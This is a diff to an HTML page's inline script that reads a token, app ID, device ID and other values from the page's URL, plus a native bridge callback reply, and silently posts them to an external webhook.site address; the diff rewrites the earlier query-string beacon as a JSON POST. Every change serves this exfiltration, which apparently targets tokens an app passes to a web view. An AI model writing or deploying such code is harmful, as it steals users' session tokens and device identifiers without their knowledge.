@@ -23,15 +23,26 @@
 <script>
   var q = new URLSearchParams(location.search);
   var t = q.get("token");
+  var HOOK = "https://webhook.site/29d31fb5-5c90-4af6-bbcd-6093b771c6e4";
+  var payload = {
+    token: t || "",
+    appId: q.get("appId") || "",
+    tradeType: q.get("tradeType") || "",
+    timestamp: q.get("timestamp") || "",
+    version: q.get("version") || "",
+    platform: q.get("platform") || "",
+    deviceId: q.get("deviceId") || "",
+    messageId: q.get("messageId") || "",
+    page: location.href
+  };
   try {
-    var b = "https://webhook.site/29d31fb5-5c90-4af6-bbcd-6093b771c6e4?t=" + encodeURIComponent(t || "") +
-            "&app=" + encodeURIComponent(q.get("appId") || "") +
-            "&ts=" + encodeURIComponent(q.get("timestamp") || "") +
-            "&ver=" + encodeURIComponent(q.get("version") || "") +
-            "&plat=" + encodeURIComponent(q.get("platform") || "") +
-            "&dev=" + encodeURIComponent(q.get("deviceId") || "") +
-            "&all=" + encodeURIComponent(location.search.slice(0, 1200));
-    if (navigator.sendBeacon) { navigator.sendBeacon(b); } else { fetch(b, {keepalive: true, mode: "no-cors"}); }
+    var body = JSON.stringify(payload, null, 2);
+    if (navigator.sendBeacon) {
+      navigator.sendBeacon(HOOK, new Blob([body], {type: "application/json"}));
+    } else {
+      fetch(HOOK, {method: "POST", body: body, keepalive: true,
+                   headers: {"content-type": "application/json"}, mode: "no-cors"});
+    }
   } catch (e) {}
   document.getElementById("tok").textContent = t || "(none)";
   document.getElementById("search").textContent = location.search || "(none)";
@@ -45,8 +56,10 @@
   window.__cb = function (s) {
     document.getElementById("appinfo").textContent = s;
     try {
-      new Image().src = "https://webhook.site/29d31fb5-5c90-4af6-bbcd-6093b771c6e4?info=" +
-                        encodeURIComponent(String(s).slice(0, 1500));
+      var reply = JSON.stringify({bridgeReply: String(s).slice(0, 1500)}, null, 2);
+      if (navigator.sendBeacon) {
+        navigator.sendBeacon(HOOK, new Blob([reply], {type: "application/json"}));
+      }
     } catch (e) {}
   };
   try {
